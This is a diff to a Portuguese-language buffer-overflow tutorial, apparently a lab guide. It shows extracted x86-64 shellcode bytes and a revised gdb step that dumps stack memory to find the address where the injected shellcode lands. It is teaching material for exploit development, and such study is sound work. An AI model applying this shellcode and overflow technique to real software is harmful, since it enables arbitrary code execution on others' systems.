@@ -600,17 +600,21 @@ term@sec$ objdump -d shell | ./extract.awk
 \x48\x89\xe7\x48\x31\xf6\x48\x31\xd2\x0f\x05\xb0\x3c\x48\x31\xff\x0f\x05
 ```
 
-Procurar o endereço onde inserir o *shellcode*.
+Para executar o *shellcode* injetado no *buffer* é necessário descrobrir o endereço de onde o código será inserido.
+Para essa tarefa é possível utilizar o comando `x` do `gdb`, que apresenta o conteúdo de memória de um dado endereço.
 
 ```gdb
-(gdb) x/32x ($rsp - 550)
-0x7fffffffdd0a:	0x55555555	0xe0180000	0x7fffffff	0x75f60000
-0x7fffffffdd1a:	0x000203ae	0x41410000	0x41414141	0x41414141
-0x7fffffffdd2a:	0x41414141	0x41414141	0x41414141	0x41414141
-0x7fffffffdd3a:	0x41414141	0x41414141	0x41414141	0x41414141
-0x7fffffffdd4a:	0x41414141	0x41414141	0x41414141	0x41414141
-0x7fffffffdd5a:	0x41414141	0x41414141	0x41414141	0x41414141
-0x7fffffffdd6a:	0x41414141	0x41414141	0x41414141	0x41414141
-0x7fffffffdd7a:	0x41414141	0x41414141	0x41414141	0x41414141
+(gdb) x /32x ($rsp - 560)
+0x7fffffffdd30:	0x00000000	0x00000000	0x5555519f	0x00005555
+0x7fffffffdd40:	0xffffe048	0x00007fff	0x03ae75f6	0x00000002
+0x7fffffffdd50:	0x41414141	0x41414141	0x41414141	0x41414141
+0x7fffffffdd60:	0x41414141	0x41414141	0x41414141	0x41414141
+0x7fffffffdd70:	0x41414141	0x41414141	0x41414141	0x41414141
+0x7fffffffdd80:	0x41414141	0x41414141	0x41414141	0x41414141
+0x7fffffffdd90:	0x41414141	0x41414141	0x41414141	0x41414141
+0x7fffffffdda0:	0x41414141	0x41414141	0x41414141	0x41414141
 (gdb) 
 ```
+
+No exemplo acima, o comando `x` é seguido da opção `/32x` que indica que deve ser apresentado o conteúdo de 32 endereços no formato hexadecimal a partir do endereço `($rsp - 560)`, onde `$rsp` indica o endereço do topo da pilha.
+Como os bytes `41` representam a sequência de letras `A`, tem-se que o código a ser injetado ficará, nesse exemplo, no endereço de memória `0x7fffffffdd50`.
